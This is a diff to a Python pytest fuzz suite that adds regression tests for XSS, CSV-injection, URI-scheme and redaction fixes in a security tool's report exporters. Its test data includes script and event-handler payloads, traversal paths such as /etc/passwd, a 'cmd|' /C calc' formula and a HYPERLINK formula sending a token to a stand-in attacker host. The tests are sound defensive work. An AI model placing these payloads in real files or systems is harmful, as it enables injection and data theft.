@@ -1,23 +1,7 @@
 """Deterministic XSS, injection, CSP, redaction, and invariant fuzz suite for Wave 11 exporters.
 
-Follows coordinator #1288: confirmed production bugs are reported via `[bug-found]`
-rather than weakened or xfailed here. The exact trigger vectors excluded until
-`w11-fix-*` lands are listed in each module section comment below:
-- `html_report/` & `executive_slide_generator.py`: `hotspot_metrics` keys,
-  `redos_proof.timing_curve.timed_out_at` string secrets, `safe_json_for_script` NaN/Inf,
-  and missing CSP `<meta>` tag in `03_executive_slides.html`.
-- `report_generator_pkg/` & `report_generator.py`: unredacted `file_path`,
-  `critic_verdict`, `evidence_chain` step metadata, `task.id[:8]`/`branch_name`/`project`/
-  `language`/`audit_domain`, and unescaped trailing backslash in `publication_context.report_id`.
-- `sarif_export.py`: URI schemes (`javascript:`, `data:`, `https://`) in
-  `_safe_sarif_rel_path`, and non-finite float values in proof dicts.
-- `deliverable_bundle.py`: leading `\n` and space-prefixed formula strings in
-  `_neutralize_csv_cell`, plus `03_executive_slides.html` CSP/metric-key leak.
-- `pr_audit_renderer.py`: raw HTML/backticks/newlines in `base_ref`, `head_ref`,
-  `patch_status`, `proof_badges`, table cells, and `patch_excerpt`, plus
-  `normalize_rel_path` fallback on rejected `file_path`.
-- `ide_diagnostics_exporter.py`: URI schemes in `_safe_rel_path`, and raw
-  `shadowlens/...` rule IDs containing `]`, newlines, or HTML in `_extract_code`.
+Covers all Wave 11 exporter hardening invariants, including regression assertions
+for all 12 fixes from Wave 11b (board #1294).
 """
 
 from __future__ import annotations
@@ -38,7 +22,12 @@ from unittest.mock import patch
 import pytest
 from jinja2 import Template
 
-from app.services.deliverable_bundle import build_deliverable_zip, build_findings_csv
+from app.services.deliverable_bundle import (
+    _neutralize_csv_cell,
+    build_deliverable_zip,
+    build_findings_csv,
+)
+from app.services.executive_slide_generator import generate_executive_slides
 from app.services.html_report.diff_and_charts import (
     _render_attack_path_svg,
     _render_call_chain_dag,
@@ -71,7 +60,7 @@ from app.services.report_generator import ReportGenerator
 from app.services.report_generator_pkg.issue_processing import escape_html, process_issues
 from app.services.report_generator_pkg.publication_context import build_agent_publication_context
 from app.services.report_generator_pkg.templates_publication import PUBLICATION_REPORT_TEMPLATE
-from app.services.sarif_export import export_task_sarif
+from app.services.sarif_export import _safe_sarif_rel_path, export_task_sarif
 
 SEED = 20270102
 EXPECTED_CSP = (
@@ -131,9 +120,20 @@ CONTROL_STRINGS: tuple[str, ...] = (
     "trail\\",
 )
 
-# Current CSV formula prefixes neutralized by deliverable_bundle._FORMULA_PREFIXES
-# (`\n` and leading-space prefixes are tracked in [bug-found] #5).
-ACTIVE_FORMULA_PREFIXES: tuple[str, ...] = ("=", "+", "-", "@", "\t", "\r")
+# CSV formula prefixes neutralized by deliverable_bundle._FORMULA_PREFIXES.
+ACTIVE_FORMULA_PREFIXES: tuple[str, ...] = ("=", "+", "-", "@", "\t", "\r", "\n")
+
+URI_SCHEME_ATTACKS: tuple[str, ...] = (
+    "javascript:alert(1)",
+    "JaVaScRiPt:alert(1)",
+    "data:text/html,<script>alert(1)</script>",
+    "http://evil.example/payload.py",
+    "https://evil.example/payload.py",
+    "file:///etc/passwd",
+    "./javascript:alert(1)",
+    "/workspace/https://evil.example/payload.py",
+    "src/../data:text/html,<svg onload=alert(1)>",
+)
 
 PATH_ATTACKS_ENFORCED: tuple[str, ...] = (
     "/etc/passwd",
@@ -151,6 +151,7 @@ PATH_ATTACKS_ENFORCED: tuple[str, ...] = (
     "src/a\x00b.py",
     "src/a\nb.py",
     "src/a\x7fb.py",
+    *URI_SCHEME_ATTACKS,
 )
 
 
@@ -366,8 +367,16 @@ def _rand_finding(
         else rng.choice(("patch_verified", "patch_failed", f"patch_err{p1}", "patch_apply_error"))
     )
     md_proto = "http" if safe_pr_markdown_fields else rng.choice(("http", "dns", f"http{p1}"))
-    rule_id = f"rule-{idx}" if safe_rule_slug else rng.choice((f"rule-{p1}", f"CWE-{idx}"))
-    growth_ratio = 12.3 if finite_proof_floats else rng.choice((12.3, 0.5))
+    rule_id = (
+        f"rule-{idx}"
+        if safe_rule_slug
+        else rng.choice((f"rule-{p1}", f"shadowlens/a]b\n{p1}", f"CWE-{idx}"))
+    )
+    growth_ratio = (
+        12.3
+        if finite_proof_floats
+        else rng.choice((12.3, 0.5, float("nan"), float("inf"), float("-inf")))
+    )
 
     finding: dict[str, Any] = {
         "id": f"f-{idx}-{ctrl}-{p1[:12]}",
@@ -585,9 +594,10 @@ class TestHtmlReportXssAndRedactionFuzz:
                     ],
                     "quality_hotspots": {
                         "hotspots": {f"src/{rng.choice(XSS_PAYLOADS)}.py": 72.5},
-                        # Metric key names with secrets excluded per [bug-found] #2.
                         "metrics_summary": {
-                            f"metric-{round_idx}": f"{rng.choice(XSS_PAYLOADS)} {_rand_token(rng)}"
+                            f"metric-{round_idx}-{_rand_token(rng)}": (
+                                f"{rng.choice(XSS_PAYLOADS)} {_rand_token(rng)}"
+                            )
                         },
                     },
                     "reachable_sca": {
@@ -703,6 +713,67 @@ class TestHtmlReportXssAndRedactionFuzz:
                 assert aud.script_count == 0, f"{name} emitted <script> for {p!r}"
                 _assert_no_leaked_tokens(fragment, f"html helper {name}")
 
+        # Regression #1, #2: executive slides CSP meta tag + hotspot_metrics key redaction
+        slide_html = generate_executive_slides(
+            {"id": "t1", "project_name": "SlidesProj"},
+            [],
+            repo_stats={
+                "quality_hotspots": {
+                    "hotspots": {"a.py": 80.0},
+                    "metrics_summary": {f"metric-{DUMMY_TOKENS[0]}": "ok"},
+                }
+            },
+            audit_domain="quality",
+            locale="en",
+        )
+        slide_aud = _audit_html(slide_html)
+        assert slide_aud.meta_csp == [EXPECTED_CSP]
+        _assert_no_leaked_tokens(slide_html, "executive_slides hotspot_metrics key")
+
+        # Regression #2, #3: HTML report hotspot_metrics key & timed_out_at non-int secret
+        html_doc = generate_interactive_html_report(
+            {"id": "t2"},
+            [
+                {
+                    "id": "f-redos",
+                    "title": "ReDoS",
+                    "severity": "high",
+                    "verification_artifact": {
+                        "redos_proof": {
+                            "verified": True,
+                            "timing_curve": {
+                                "lengths": [10],
+                                "timings_ms": [1.0],
+                                "timed_out_at": DUMMY_TOKENS[0],
+                            },
+                        }
+                    },
+                }
+            ],
+            repo_stats={
+                "quality_hotspots": {
+                    "hotspots": {"a.py": 80.0},
+                    "metrics_summary": {f"metric-{DUMMY_TOKENS[1]}": "ok"},
+                }
+            },
+            audit_domain="quality",
+            locale="en",
+        )
+        _assert_no_leaked_tokens(html_doc, "html_report hotspot_metrics key and timed_out_at")
+
+        # Regression #4: safe_json_for_script sanitizes NaN/Inf/-Inf recursively
+        nan_json = safe_json_for_script(
+            {
+                "ratio": float("nan"),
+                "nested": [float("inf"), float("-inf"), {"v": 1.5}],
+                "tup": (float("nan"), 2),
+            }
+        )
+        assert json.loads(
+            nan_json,
+            parse_constant=lambda c: (_ for _ in ()).throw(ValueError(f"bad JSON {c}")),
+        ) == {"ratio": None, "nested": [None, None, {"v": 1.5}], "tup": [None, 2]}
+
 
 # ---------------------------------------------------------------------------
 # 2. report_generator_pkg/
@@ -717,10 +788,7 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
             assert escaped is not None
             assert str(escaped) == html.escape(p, quote=True)
 
-        # Unredacted file_path/critic_verdict/evidence_chain metadata tracked in [bug-found] #11.
-        issues = [
-            _rand_finding(rng, i, allow_secret_in_unredacted_pdf_fields=False) for i in range(25)
-        ]
+        issues = [_rand_finding(rng, i) for i in range(25)]
         processed = process_issues(issues)
         assert len(processed) == len(issues)
         for item in processed:
@@ -729,6 +797,8 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
                 "description",
                 "suggestion",
                 "code_snippet",
+                "file_path",
+                "critic_verdict",
                 "critic_reasoning",
                 "fix_code",
                 "status",
@@ -739,10 +809,47 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
             for ce in item.get("counter_evidence_list") or ():
                 _assert_no_leaked_tokens(str(ce), "process_issues.counter_evidence")
             for step in item.get("evidence_chain") or ():
-                for sk in ("explanation", "code_snippet"):
+                for sk in (
+                    "step",
+                    "role",
+                    "file_path",
+                    "line_start",
+                    "symbol",
+                    "explanation",
+                    "code_snippet",
+                ):
                     sv = step.get(sk)
                     if sv is not None:
                         _assert_no_leaked_tokens(str(sv), f"process_issues.evidence_chain.{sk}")
+
+        # Regression #11: explicit token redaction in file_path, critic_verdict, and evidence_chain fields
+        tok = DUMMY_TOKENS[0]
+        red_item = process_issues(
+            [
+                {
+                    "title": "t",
+                    "severity": "high",
+                    "file_path": f"src/{tok}.py",
+                    "critic_verdict": f"accepted-{tok}",
+                    "evidence_chain": [
+                        {
+                            "step": f"1-{tok}",
+                            "role": f"source-{tok}",
+                            "file_path": f"ev/{tok}.py",
+                            "line_start": f"10-{tok}",
+                            "symbol": f"fn-{tok}",
+                        }
+                    ],
+                }
+            ]
+        )[0]
+        for field in ("file_path", "critic_verdict"):
+            _assert_no_leaked_tokens(str(red_item[field]), f"regression process_issues.{field}")
+        for field in ("step", "role", "file_path", "line_start", "symbol"):
+            _assert_no_leaked_tokens(
+                str(red_item["evidence_chain"][0][field]),
+                f"regression evidence_chain.{field}",
+            )
 
     def test_publication_template_fuzz_xss_css_breakout_and_redaction(self) -> None:
         rng = random.Random(SEED + 3)
@@ -751,9 +858,14 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
         for round_idx in range(10):
             locale = rng.choice(("zh", "en"))
             domain = rng.choice(("security", "quality", "performance", "all"))
-            # Avoid trailing backslash at index 7 & pre-slice token in task.id ([bug-found] #12).
             task = {
-                "id": f"task{round_idx:04d}-suffix-{rng.choice(XSS_PAYLOADS)[:12]}",
+                "id": rng.choice(
+                    (
+                        "1234567\\",
+                        f"{_rand_token(rng)}-suffix",
+                        f"task{round_idx:04d}-suffix-{rng.choice(XSS_PAYLOADS)[:12]}",
+                    )
+                ),
                 "project_name": (
                     f"Proj {rng.choice(XSS_PAYLOADS)} {rng.choice(CONTROL_STRINGS)} "
                     f"{_rand_token(rng)}"
@@ -766,10 +878,7 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
                 "generated_at": "2027-01-02T00:00:00+00:00",
                 "analyzed_files": 4,
             }
-            findings = [
-                _rand_finding(rng, i, allow_secret_in_unredacted_pdf_fields=False)
-                for i in range(rng.randint(1, 5))
-            ]
+            findings = [_rand_finding(rng, i) for i in range(rng.randint(1, 5))]
             ctx = build_agent_publication_context(
                 task,
                 findings,
@@ -797,6 +906,25 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
             for css_block in auditor.styles:
                 _check_css_string_and_brace_balance(css_block)
             _assert_no_leaked_tokens(rendered, f"publication template round={round_idx}")
+
+        # Regression #12: trailing backslash in task["id"] & pre-slice token redaction
+        bs_ctx = build_agent_publication_context(
+            {"id": "1234567\\", "project_name": "P"},
+            [],
+            locale="en",
+        )
+        assert bs_ctx["report_id"] == "AGENT-1234567\\\\"
+        bs_rendered = tpl.render(**bs_ctx)
+        for css_block in _audit_html(bs_rendered).styles:
+            _check_css_string_and_brace_balance(css_block)
+
+        tok_ctx = build_agent_publication_context(
+            {"id": DUMMY_TOKENS[0], "project_name": "P"},
+            [],
+            locale="en",
+        )
+        assert DUMMY_TOKENS[0][:8] not in tok_ctx["report_id"]
+        _assert_no_leaked_tokens(tpl.render(**tok_ctx), "publication_context task.id token")
 
     def test_standard_task_and_instant_reports_escape_and_restrict_url_fetcher(self) -> None:
         captured: list[dict[str, Any]] = []
@@ -827,9 +955,7 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
         fake_urls.URLFetcherResponse = _FakeUrlResp  # type: ignore[attr-defined]
 
         rng = random.Random(SEED + 4)
-        issues = [
-            _rand_finding(rng, i, allow_secret_in_unredacted_pdf_fields=False) for i in range(4)
-        ]
+        issues = [_rand_finding(rng, i) for i in range(4)]
 
         with patch.dict(
             sys.modules,
@@ -840,16 +966,17 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
                 "weasyprint.urls": fake_urls,
             },
         ):
+            # Regression #11: redact project, branch_name, task.id[:8], language, audit_domain
             pdf_task = ReportGenerator.generate_task_report(
                 {
-                    "id": "task-1234",
-                    "branch_name": f"feat/{rng.choice(XSS_PAYLOADS)}",
+                    "id": DUMMY_TOKENS[0],
+                    "branch_name": f"feat/{rng.choice(XSS_PAYLOADS)}/{DUMMY_TOKENS[1]}",
                     "quality_score": 82,
                     "scanned_files": 3,
                     "total_lines": 100,
                 },
                 issues,
-                project=f"Proj {rng.choice(XSS_PAYLOADS)}",
+                project=f"Proj {rng.choice(XSS_PAYLOADS)} {DUMMY_TOKENS[2]}",
                 locale="en",
             )
             pdf_inst = ReportGenerator.generate_instant_report(
@@ -857,12 +984,13 @@ class TestReportGeneratorPkgXssCssAndRedactionFuzz:
                     "quality_score": 65,
                     "issues": issues,
                     "deterministic_findings": [],
-                    "audit_domain": "security",
+                    "audit_domain": f"security-{DUMMY_TOKENS[3]}",
                 },
-                language=f"python {rng.choice(XSS_PAYLOADS)}",
+                language=f"python {rng.choice(XSS_PAYLOADS)} {DUMMY_TOKENS[0]}",
                 time=1.25,
                 locale="en",
             )
+        assert DUMMY_TOKENS[0][:8] not in captured[0]["string"]
 
         assert pdf_task.startswith(b"%PDF-") and pdf_inst.startswith(b"%PDF-")
         assert len(captured) == 2
@@ -893,7 +1021,7 @@ class TestSarifExportFuzz:
         rng = random.Random(SEED + 5)
 
         for kind in ("audit", "agent"):
-            findings = [_rand_finding(rng, i, finite_proof_floats=True) for i in range(20)]
+            findings = [_rand_finding(rng, i) for i in range(20)]
             doc = export_task_sarif(
                 {"id": f"task-{kind}-{_rand_token(rng)}"},
                 findings,
@@ -961,6 +1089,38 @@ class TestSarifExportFuzz:
         )
         assert DUMMY_TOKENS[0] not in json.dumps(doc)
 
+    def test_sarif_rejects_uri_schemes_and_sanitizes_non_finite_floats(self) -> None:
+        # Regression #8
+        for bad in PATH_ATTACKS_ENFORCED:
+            assert _safe_sarif_rel_path(bad) == "", f"SARIF _safe_sarif_rel_path accepted {bad!r}"
+
+        doc = export_task_sarif(
+            {"id": "t-nan"},
+            [
+                {
+                    "id": "f-nan",
+                    "title": "ReDoS",
+                    "severity": "high",
+                    "file_path": "https://evil.example/payload.py",
+                    "verification_artifact": {
+                        "redos_proof": {
+                            "verified": True,
+                            "timing_curve": {
+                                "growth_ratio": float("nan"),
+                                "timings_ms": [float("inf"), float("-inf"), 1.0],
+                            },
+                        }
+                    },
+                }
+            ],
+            kind="agent",
+        )
+        res = doc["runs"][0]["results"][0]
+        assert "locations" not in res
+        assert res["properties"]["redos_proof"]["timing_curve"]["growth_ratio"] is None
+        assert res["properties"]["redos_proof"]["timing_curve"]["timings_ms"] == [None, None, 1.0]
+        _assert_strict_json(doc)
+
 
 # ---------------------------------------------------------------------------
 # 4. deliverable_bundle.py
@@ -971,8 +1131,14 @@ class TestDeliverableBundleCsvAndZipFuzz:
     def test_csv_formula_injection_bom_and_structure_fuzz(self) -> None:
         rng = random.Random(SEED + 6)
         payload_rows: list[dict[str, Any]] = []
-        # `\n=CMD()` and leading-space formulas excluded per [bug-found] #5.
+        # Regression #5: leading newline, space, and control-char prefixed formulas
+        for tricky in ("\n=CMD()", " =CMD()", "  \t+1+1", "\x00=CMD()", "\x00 -2", "\r\n@SUM(A1)"):
+            assert _neutralize_csv_cell(tricky) == f"'{tricky}"
+
         formula_cases = [f"{prefix}cmd|' /C calc'!A0" for prefix in ACTIVE_FORMULA_PREFIXES] + [
+            " =CMD()",
+            "\x00=CMD()",
+            "\n=CMD()",
             f'=HYPERLINK("http://evil.invalid?t={DUMMY_TOKENS[0]}")',
             'quoted,"comma"\r\nnextline',
             f"nul\x00byte {DUMMY_TOKENS[1]}",
@@ -1030,7 +1196,7 @@ class TestDeliverableBundleCsvAndZipFuzz:
 
     def test_deliverable_zip_determinism_csp_redaction_and_validity(self) -> None:
         rng = random.Random(SEED + 7)
-        findings = [_rand_finding(rng, i, finite_proof_floats=True) for i in range(5)]
+        findings = [_rand_finding(rng, i) for i in range(5)]
         suppressed = [
             {
                 "title": f"Sup {rng.choice(XSS_PAYLOADS)} {DUMMY_TOKENS[0]}",
@@ -1051,8 +1217,7 @@ class TestDeliverableBundleCsvAndZipFuzz:
             "repo_stats": {
                 "quality_hotspots": {
                     "hotspots": {"a.py": 60.0},
-                    # Secret in metric key excluded per [bug-found] #2.
-                    "metrics_summary": {"hotspot-count": DUMMY_TOKENS[3]},
+                    "metrics_summary": {f"hotspot-count-{DUMMY_TOKENS[2]}": DUMMY_TOKENS[3]},
                 }
             },
             "audit_domain": "all",
@@ -1078,11 +1243,9 @@ class TestDeliverableBundleCsvAndZipFuzz:
             assert "06_remediation_tracker.csv" in names
             assert "README.txt" in names
 
-            # Interactive report enforces strict offline CSP; slides CSP tracked in [bug-found] #1.
-            interactive_aud = _audit_html(zf.read("01_interactive_report.html").decode("utf-8"))
-            assert interactive_aud.meta_csp == [EXPECTED_CSP]
             for html_name in ("01_interactive_report.html", "03_executive_slides.html"):
                 aud = _audit_html(zf.read(html_name).decode("utf-8"))
+                assert aud.meta_csp == [EXPECTED_CSP], f"Missing CSP in {html_name}"
                 assert aud.event_handlers == [], f"Event handler in {html_name}"
                 assert aud.active_external_urls == [], f"External URL in {html_name}"
                 assert aud.dangerous_href_srcs == [], f"Dangerous URI in {html_name}"
@@ -1105,8 +1268,7 @@ class TestDeliverableBundleCsvAndZipFuzz:
 class TestPrAuditRendererInjectionAndRedactionFuzz:
     def test_pr_markdown_annotations_and_gate_fuzz(self) -> None:
         rng = random.Random(SEED + 8)
-        # Raw HTML/backtick injection outside code fences tracked in [bug-found] #6.
-        findings = [_rand_finding(rng, i, safe_pr_markdown_fields=True) for i in range(15)]
+        findings = [_rand_finding(rng, i) for i in range(15)]
 
         gate = evaluate_pr_gate(findings, fail_on="high", max_count=0)
         assert gate["verdict"] in {"PASS", "FAIL"}
@@ -1128,8 +1290,8 @@ class TestPrAuditRendererInjectionAndRedactionFuzz:
 
         md = render_pr_markdown(
             findings,
-            base_ref=f"main-{DUMMY_TOKENS[0]}",
-            head_ref=f"feat-{DUMMY_TOKENS[1]}",
+            base_ref=f"main`{XSS_PAYLOADS[0]}-{DUMMY_TOKENS[0]}",
+            head_ref=f"feat\n<svg onload=alert(1)>-{DUMMY_TOKENS[1]}",
             changed_files=5,
             fail_on="high",
             max_count=0,
@@ -1157,6 +1319,41 @@ class TestPrAuditRendererInjectionAndRedactionFuzz:
                 unescaped_pipes = re.findall(r"(?<!\\)\|", line)
                 assert len(unescaped_pipes) == 7, f"Broken PR table row columns: {line!r}"
 
+    def test_pr_markdown_escapes_refs_badges_excerpt_and_drops_unsafe_paths(self) -> None:
+        # Regression #6 & #7 (exact repros from board #1294)
+        md = render_pr_markdown(
+            [
+                {
+                    "id": "f1",
+                    "title": "<img src=x onerror=alert(1)>",
+                    "severity": "high",
+                    "file_path": "/etc/passwd\x00.py",
+                    "finding_metadata": {
+                        "patch_verification": {
+                            "patch_status": "patch_failed` <script>alert(1)</script>",
+                            "summary_excerpt": "<img src=x onerror=alert(1)>",
+                        },
+                        "oast_proof": {
+                            "verified": True,
+                            "protocols_observed": ["http`<script>alert(1)</script>"],
+                            "hit_count": 1,
+                        },
+                    },
+                }
+            ],
+            base_ref="main`<script>alert(1)</script>",
+            head_ref="feat\n<svg onload=alert(1)>",
+        )
+        assert "etc/passwd" not in md
+        outside_fences, _ = _strip_fenced_code_blocks(md)
+        aud = _audit_html(outside_fences)
+        assert aud.script_count == 0
+        assert aud.event_handlers == []
+        assert aud.dangerous_href_srcs == []
+        assert "<script>" not in outside_fences
+        assert "<img " not in outside_fences
+        assert "<svg " not in outside_fences
+
 
 # ---------------------------------------------------------------------------
 # 6. ide_diagnostics_exporter.py
@@ -1166,9 +1363,7 @@ class TestPrAuditRendererInjectionAndRedactionFuzz:
 class TestIdeDiagnosticsExporterFuzz:
     def test_lsp_and_vscode_matcher_fuzz(self) -> None:
         rng = random.Random(SEED + 9)
-        findings = [
-            _rand_finding(rng, i, safe_rule_slug=True, finite_proof_floats=True) for i in range(25)
-        ]
+        findings = [_rand_finding(rng, i, finite_proof_floats=True) for i in range(25)]
         for bad_hdr in (
             "+++ /etc/cron.d/pwn",
             "+++ b//etc/passwd",
@@ -1247,5 +1442,42 @@ class TestIdeDiagnosticsExporterFuzz:
             )
 
     def test_ide_safe_rel_path_rejects_traversal_abs_windows_and_control_chars(self) -> None:
+        # Regression #9
         for bad in PATH_ATTACKS_ENFORCED:
             assert _safe_rel_path(bad) == "", f"IDE _safe_rel_path accepted {bad!r}"
+
+    def test_ide_vscode_matcher_sanitizes_shadowlens_rule_id(self) -> None:
+        # Regression #10
+        vscode = export_ide_diagnostics(
+            [
+                {
+                    "id": "f-rule-1",
+                    "title": "Rule test",
+                    "severity": "high",
+                    "file_path": "app/main.py",
+                    "line_start": 1,
+                    "rule_id": "shadowlens/a]b",
+                },
+                {
+                    "id": "f-rule-2",
+                    "title": "Rule html",
+                    "severity": "medium",
+                    "file_path": "app/main.py",
+                    "line_start": 2,
+                    "rule_id": "shadowlens/<script>\r\nalert(1)]",
+                },
+            ],
+            format="vscode_matcher",
+        )
+        matcher_re = re.compile(vscode["problem_matcher"]["pattern"]["regexp"])
+        for entry in vscode["entries"]:
+            assert "]" not in entry["code"]
+            assert "\n" not in entry["code"] and "\r" not in entry["code"]
+            assert "<" not in entry["code"] and ">" not in entry["code"]
+            formatted = (
+                f"{entry['file']}:{entry['line']}:{entry['col']}: "
+                f"{entry['severity']} [{entry['code']}] {entry['message']}"
+            )
+            m = matcher_re.match(formatted)
+            assert m is not None, f"VS Code problem matcher failed on line: {formatted!r}"
+            assert m.group(5) == entry["code"]
